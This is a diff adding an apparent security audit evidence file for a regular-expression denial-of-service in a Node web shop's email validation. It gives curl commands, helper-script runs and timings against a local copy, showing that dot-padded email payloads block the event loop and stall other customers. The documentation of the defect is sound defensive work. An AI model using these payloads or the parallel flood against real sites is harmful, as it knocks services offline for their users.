@@ -1,0 +1,45 @@
+ROO-1  Email regex /^[^\s@]+@[^\s@]+\.[^\s@]+$/ backtracks quadratically and blocks the event loop (src/shop/routes.ts:141 and :62)
+Setup: private copy of the store, cwd=clean, PORT=4691 DATA_DIR=<evidence>/work/data1 OUTBOX_DIR=<evidence>/work/out1 node src/main.ts
+Helper scripts: evidence/defects/work/roo1.sh, roo1-flood.sh, roo1-direct.mjs
+
+$ curl -s -o /dev/null -w "baseline GET / time_total=%{time_total}s
+" http://127.0.0.1:4691/
+baseline GET / time_total=0.000845s
+
+== 1. Anonymous POST /odstoupeni (no cookie, no Origin), email = "a@" + N dots + "@", with a GET / sent 0.3 s later ==
+$ ./roo1.sh 4691 600
+body bytes: 636
+POST /odstoupeni status=422 time_total=0.001281s
+concurrent GET / (sent 0.3s after the POST) status=200 time_total=0.000866s
+Zadejte prosím platný e-mail.
+
+$ ./roo1.sh 4691 60000
+body bytes: 60036
+POST /odstoupeni status=422 time_total=1.705681s
+concurrent GET / (sent 0.3s after the POST) status=200 time_total=1.396628s
+Zadejte prosím platný e-mail.
+
+== 2. Same at the checkout form, POST /pokladna with Cookie kb_basket=1x1 (validateCustomer, line 62) ==
+$ curl -X POST http://127.0.0.1:4691/pokladna -H 'Cookie: kb_basket=1x1' --data 'name=xx&email=a%40<600 dots>%40&street=Ulice+1&city=Praha&postal_code=11000'
+dots=600 POST /pokladna status=422 time_total=0.004886s
+Zadejte prosím platný e-mail.
+$ curl -X POST http://127.0.0.1:4691/pokladna -H 'Cookie: kb_basket=1x1' --data 'name=xx&email=a%40<60000 dots>%40&street=Ulice+1&city=Praha&postal_code=11000'
+dots=60000 POST /pokladna status=422 time_total=1.694322s
+Zadejte prosím platný e-mail.
+
+== 3. Slow path timed in-process: validateCustomer() imported from clean/src/shop/routes.ts, warm-up then best of 3 ==
+$ node roo1-direct.mjs clean/src/shop/routes.ts
+dots=600 email.length=603 validateCustomer best of 3: 0.272 ms errors=["Zadejte prosím platný e-mail."]
+dots=60000 email.length=60003 validateCustomer best of 3: 1689.002 ms errors=["Zadejte prosím platný e-mail."]
+data x100 -> time x6211
+
+== 4. Five such anonymous requests in parallel; a customer GET / sent 0.3 s later ==
+$ ./roo1-flood.sh 4691 5
+attack 1 POST /odstoupeni status=422 time_total=1.701473s
+attack 2 POST /odstoupeni status=422 time_total=3.388086s
+attack 3 POST /odstoupeni status=422 time_total=5.052173s
+attack 4 POST /odstoupeni status=422 time_total=6.758860s
+attack 5 POST /odstoupeni status=422 time_total=8.444807s
+customer GET / (sent 0.3s after the attacks) status=200 time_total=8.135970s
+
+WHY WRONG: one anonymous ~60 KB form POST costs ~1.7 s of pure CPU in the email regex (100x the dots -> ~5000x the time, quadratic), and because it runs on the single Node event loop every other request waits: a plain GET / that takes ~1 ms took ~1.3 s behind one request and ~8 s behind five, so a small loop of such posts keeps the store offline.
